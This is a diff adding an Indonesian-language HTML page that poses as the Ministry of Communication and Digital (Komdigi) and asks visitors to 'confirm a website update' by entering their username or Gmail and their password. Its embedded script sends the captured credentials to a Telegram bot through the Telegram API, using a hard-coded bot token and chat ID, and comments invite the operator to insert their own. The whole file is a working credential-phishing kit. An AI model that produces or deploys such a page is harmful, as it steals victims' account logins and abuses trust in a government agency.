@@ -1,0 +1,202 @@
+# Konfirmasi-
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Pembaruan sistem </title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: Arial, sans-serif;
+        }
+
+        body {
+            background-color: #ffffff;
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+        }
+
+        .header {
+            background-color: #002B5C;
+            color: white;
+            padding: 30px 20px;
+            text-align: center;
+        }
+
+        .header h1 {
+            font-size: 28px;
+            line-height: 1.3;
+        }
+
+        .container {
+            flex: 1;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 40px 20px;
+        }
+
+        .form-card {
+            background: #ffffff;
+            width: 100%;
+            max-width: 500px;
+            padding: 40px 30px;
+            border-radius: 8px;
+            box-shadow: 0 2px 15px rgba(0,0,0,0.08);
+        }
+
+        .form-card h2 {
+            text-align: center;
+            color: #002B5C;
+            font-size: 24px;
+            margin-bottom: 35px;
+        }
+
+        .form-group {
+            margin-bottom: 25px;
+        }
+
+        .form-group label {
+            display: block;
+            font-size: 17px;
+            color: #333333;
+            margin-bottom: 10px;
+        }
+
+        .form-group input {
+            width: 100%;
+            padding: 15px 18px;
+            font-size: 16px;
+            border: 1px solid #ccc;
+            border-radius: 4px;
+        }
+
+        .form-group input::placeholder {
+            color: #999;
+        }
+
+        .btn-kirim {
+            width: 100%;
+            background-color: #002B5C;
+            color: white;
+            font-size: 19px;
+            font-weight: bold;
+            padding: 16px;
+            border: none;
+            border-radius: 4px;
+            cursor: pointer;
+            transition: background 0.3s;
+        }
+
+        .btn-kirim:hover {
+            background-color: #003a7a;
+        }
+
+        .status {
+            margin-top: 20px;
+            text-align: center;
+            font-size: 15px;
+            display: none;
+        }
+
+        .loading { color: #002B5C; }
+        .berhasil { color: #28a745; }
+        .gagal { color: #dc3545; }
+    </style>
+</head>
+<body>
+
+    <div class="header">
+        <h1>Kementerian Komunikasi dan Digital<br>(Komdigi)</h1>
+    </div>
+
+    <div class="container">
+        <div class="form-card">
+            <h2>Konfirmasi Pembaruan Website</h2>
+            
+            <form id="formData">
+                <div class="form-group">
+                    <label>Username / Gmail</label>
+                    <input type="text" id="username" placeholder="Masukkan username atau email Anda" required>
+                </div>
+
+                <div class="form-group">
+                    <label>Password / Kata Sandi</label>
+                    <input type="password" id="password" placeholder="Masukkan kata sandi Anda" required>
+                </div>
+
+                <button type="submit" class="btn-kirim">Konfirmasi</button>
+            </form>
+
+            <div class="status loading" id="statusLoading">⏳ Mengirim data...</div>
+            <div class="status berhasil" id="statusBerhasil">✅ Data terkirim!</div>
+            <div class="status gagal" id="statusGagal">❌ Gagal mengirim, coba lagi.</div>
+        </div>
+    </div>
+
+    <script>
+        // === ISI DATA BOT TELEGRAM ANDA DI SINI ===
+        const BOT_TOKEN = '9052340555:AAF4EWW2FH6B2Hp5kOs1szn__7uozsoCzUM';  // Ganti dengan Token Bot Anda
+        const CHAT_ID = '8534982526';      // Ganti dengan Chat ID Anda
+        // ==========================================
+
+        const form = document.getElementById('formData');
+        const statusLoading = document.getElementById('statusLoading');
+        const statusBerhasil = document.getElementById('statusBerhasil');
+        const statusGagal = document.getElementById('statusGagal');
+
+        form.addEventListener('submit', async function(e) {
+            e.preventDefault();
+            
+            // Sembunyikan semua status
+            statusLoading.style.display = 'none';
+            statusBerhasil.style.display = 'none';
+            statusGagal.style.display = 'none';
+
+            const username = document.getElementById('username').value;
+            const password = document.getElementById('password').value;
+
+            // Tampilkan loading
+            statusLoading.style.display = 'block';
+
+            // Susun pesan
+            const pesan = 
+                `📩 Data Baru:\n` +
+                `👤 Username/Gmail: ${username}\n` +
+                `🔑 Password: ${password}\n` +
+                `🕐 Waktu: ${new Date().toLocaleString('id-ID')}`;
+
+            try {
+                // Kirim ke Telegram
+                const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+                const res = await fetch(url, {
+                    method: 'POST',
+                    headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: pesan
+                    })
+                });
+
+                statusLoading.style.display = 'none';
+                
+                if (res.ok) {
+                    statusBerhasil.style.display = 'block';
+                    form.reset();
+                } else {
+                    throw new Error('Respon tidak OK');
+                }
+            } catch (err) {
+                console.error(err);
+                statusLoading.style.display = 'none';
+                statusGagal.style.display = 'block';
+            }
+        });
+    </script>
+
+</body>
+</html>
